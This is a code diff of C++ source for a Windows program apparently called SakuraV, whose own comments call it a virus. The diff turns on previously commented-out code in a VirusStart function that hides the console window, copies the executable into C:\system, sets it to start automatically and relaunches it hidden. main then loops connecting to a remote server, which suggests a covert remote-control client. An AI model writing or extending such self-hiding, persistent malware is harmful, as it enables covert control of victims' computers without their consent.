@@ -46,6 +46,8 @@ void start_opening() {
 	return;
 }
 
+
+
 //复制自己
 bool copy_me(const std::filesystem::path dst) {
 	 
@@ -67,12 +69,12 @@ void hideFolderCmd(const std::string& folderPath) {
 	system(command.c_str());
 }
 
-int main() {
-/*	HWND hwnd = GetConsoleWindow();
+int VirusStart() {
+	HWND hwnd = GetConsoleWindow();
 	ShowWindow(hwnd, SW_HIDE);
 	std::string path = GetDir();
-	if (path !="C:\\system\\SakuraV.exe") {
-		
+	if (path != "C:\\system\\SakuraV.exe") {
+
 		if (!std::filesystem::exists("C:\\system")) {
 			std::filesystem::create_directory("C:\\system");
 		}
@@ -80,9 +82,20 @@ int main() {
 		bool is_ok = copy_me("C:\\system\\SakuraV.exe");
 		start_opening();
 		HINSTANCE result = ShellExecuteA(NULL, "open", "C:\\system\\SakuraV.exe", NULL, "C:\\system\\", SW_HIDE);
-		return 0;
-	}*/
+		return 1;
+	}
+	return 0;
+}
 
+int main() {
+
+	// 检查是否开启病毒功能
+	if (SakuraV_info::virus_start) {
+		int result = VirusStart();
+		if (result == 1) {
+			return 0;
+		}
+	}
 	//循环连接服务器
 	while (true) {
 		start_connect();
